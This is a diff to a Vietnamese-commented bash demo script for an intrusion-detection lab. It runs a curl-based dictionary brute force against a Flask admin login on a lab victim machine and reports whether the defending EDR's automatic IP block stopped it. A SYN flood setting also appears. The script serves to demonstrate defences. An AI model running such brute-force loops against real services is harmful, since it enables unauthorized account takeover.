@@ -30,6 +30,7 @@ SYN_TARGET="${SYN_TARGET:-172.16.212.4}"   # eth1 máy nạn nhân
 SYN_IFACE="${SYN_IFACE:-ens36}"            # card mạng tấn công trên máy hacker
 SYN_PORT="${SYN_PORT:-$WEB_PORT}"          # cổng đích của SYN flood
 SYN_SECS="${SYN_SECS:-25}"                 # thời lượng mỗi đợt
+BRUTE_DELAY="${BRUTE_DELAY:-1}"            # giây giữa hai lần thử mật khẩu (brute force)
 START_AT="${1:-1}"
 
 # IP máy tấn công: tự suy ra theo đường tới máy nạn nhân nếu chưa đặt.
@@ -112,33 +113,68 @@ fi
 # ------------------------------------------------------------------------------
 if banner 2 "Dò mật khẩu đăng nhập web (admin) — brute force"; then
     need curl "sudo apt install curl"
-    # Từ điển dài, mật khẩu THẬT 'admin123' ở gần cuối → các lần thất bại trải đều,
-    # Agent kịp phát hiện brute force và AI kịp phân tích TRƯỚC khi dò ra mật khẩu.
+    # Từ điển DÀI, mật khẩu THẬT 'admin123' ở CUỐI → kẻ tấn công phải thử nhiều lần,
+    # đủ thời gian để Agent phát hiện brute force và (nếu bật Full Auto) tự chặn IP
+    # nguồn TRƯỚC khi dò tới mật khẩu thật. Khi IP đã bị chặn ở tường lửa máy nạn
+    # nhân, các request sau không kết nối được (curl trả 000) → script DỪNG và báo
+    # "không lấy được mật khẩu" để chứng minh việc chặn có hiệu lực.
     printf '%s\n' admin 123456 password root 1234 letmein qwerty abc123 test toor \
-        111111 pass123 ubuntu changeme secret welcome monkey dragon master admin123 > "$PWLIST"
+        111111 pass123 ubuntu changeme secret welcome monkey dragon master \
+        p@ssw0rd admin1 adminadmin login passw0rd 12345678 iloveyou flask web123 \
+        rootroot toor123 qazwsx trustno1 hunter2 superman admin123 > "$PWLIST"
     cnt=$(wc -l < "$PWLIST")
-    printf '  (từ điển %s mật khẩu cho user "admin" — "admin123" (thật) ở cuối; thử tuần tự)\n' "$cnt"
+    printf '  (từ điển %s mật khẩu cho user "admin" — "admin123" (thật) ở CUỐI; %ss/lần)\n' "$cnt" "$BRUTE_DELAY"
+    printf '%s  Kỳ vọng Full Auto: bị chặn IP giữa chừng → curl 000 → DỪNG, chưa tới "admin123".%s\n' "$c_eye" "$c_off"
     pause
-    found=""
+    found=""; blocked=0; nfail=0; tried=0
     while IFS= read -r pw; do
-        code="$(curl -s -o /dev/null -w '%{http_code}' -c "$COOKIE" \
+        tried=$((tried+1))
+        # --connect-timeout/--max-time: khi IP bị chặn, kết nối không thiết lập được
+        # → curl in "000" và exit != 0 (không treo chờ lâu).
+        code="$(curl -s -o /dev/null -w '%{http_code}' --connect-timeout 3 --max-time 6 -c "$COOKIE" \
             --data-urlencode "username=admin" --data-urlencode "password=$pw" \
-            "http://$VICTIM:$WEB_PORT/login")"
-        loc="$(curl -s -o /dev/null -w '%{redirect_url}' -b "$COOKIE" "http://$VICTIM:$WEB_PORT/dashboard")"
+            "http://$VICTIM:$WEB_PORT/login")" || code="000"
+        if [[ "$code" == "000" ]]; then
+            nfail=$((nfail+1))
+            printf '%s  [x] admin : %-10s → KHÔNG kết nối được tới %s:%s (nghi đã bị chặn IP)%s\n' \
+                "$c_warn" "$pw" "$VICTIM" "$WEB_PORT" "$c_off"
+            (( nfail >= 2 )) && { blocked=1; break; }
+            sleep "$BRUTE_DELAY"; continue
+        fi
+        loc="$(curl -s -o /dev/null -w '%{redirect_url}' --connect-timeout 3 --max-time 6 -b "$COOKIE" \
+            "http://$VICTIM:$WEB_PORT/dashboard")" || loc="__CONNFAIL__"
+        if [[ "$loc" == "__CONNFAIL__" ]]; then
+            nfail=$((nfail+1))
+            printf '%s  [x] admin : %-10s → mất kết nối khi kiểm tra đăng nhập (nghi đã bị chặn IP)%s\n' \
+                "$c_warn" "$pw" "$c_off"
+            (( nfail >= 2 )) && { blocked=1; break; }
+            sleep "$BRUTE_DELAY"; continue
+        fi
+        nfail=0
         if [[ "$loc" != *"/login"* ]]; then
             printf '%s  [+] admin : %s  → ĐĂNG NHẬP THÀNH CÔNG%s\n' "$c_eye" "$pw" "$c_off"
             found="$pw"; break
-        else
-            printf '  [-] admin : %-10s (thất bại, http %s)\n' "$pw" "$code"
         fi
-        sleep 1
+        printf '  [-] admin : %-10s (thất bại, http %s)\n' "$pw" "$code"
+        sleep "$BRUTE_DELAY"
     done < "$PWLIST"
-    [[ -z "$found" ]] && printf '%s  (không dò ra — kiểm tra web còn sống không)%s\n' "$c_warn" "$c_off"
+
+    echo
+    if (( blocked )); then
+        printf '%s  🛑 BỊ CHẶN sau %s lần thử: LARP EDR (Full Auto) đã chặn IP %s ở tường lửa máy nạn nhân.%s\n' \
+            "$c_eye" "$tried" "$ATTACKER" "$c_off"
+        printf '%s     Brute force DỪNG giữa chừng — KHÔNG lấy được mật khẩu "admin123".%s\n' "$c_eye" "$c_off"
+    elif [[ -n "$found" ]]; then
+        printf '%s  ⚠ Dò ra mật khẩu TRƯỚC khi bị chặn. Nghĩa là Full Auto chưa bật (Settings → Auto → Save),%s\n' "$c_warn" "$c_off"
+        printf '%s     hoặc chặn chậm hơn tốc độ dò — tăng BRUTE_DELAY (vd BRUTE_DELAY=2 bash %s 2) để demo rõ hơn.%s\n' "$c_warn" "$0" "$c_off"
+    else
+        printf '%s  (không dò ra và không bị chặn — kiểm tra web còn sống ở %s:%s không)%s\n' "$c_warn" "$VICTIM" "$WEB_PORT" "$c_off"
+    fi
     eye "sự cố 'Authentication brute force' (~75đ) trên dịch vụ flask_web khi số lần thất bại vượt ngưỡng."
-    eye "tab Diễn biến: N lần thất bại rồi 1 lần thành công từ cùng IP $ATTACKER."
+    eye "Full Auto BẬT: hệ thống tự 'Chặn IP' $ATTACKER (tự gỡ sau 30 phút). Full Auto TẮT: chỉ đề xuất, cần phê duyệt."
     ask "đăng nhập thất bại bao nhiêu lần, có lần nào thành công chưa?"
     ask "điểm 75 này từ đâu ra? (xem khối 'Phép tính khớp điểm' — bấm luật để nhảy tới rule thật)"
-    act "tab Trợ lý ứng phó AI → 'Chặn IP' nguồn $ATTACKER (Bán tự động: cần phê duyệt)."
+    act "nếu chưa bật Full Auto: tab Trợ lý ứng phó AI → 'Chặn IP' nguồn $ATTACKER (cần phê duyệt)."
 fi
 
 # ------------------------------------------------------------------------------
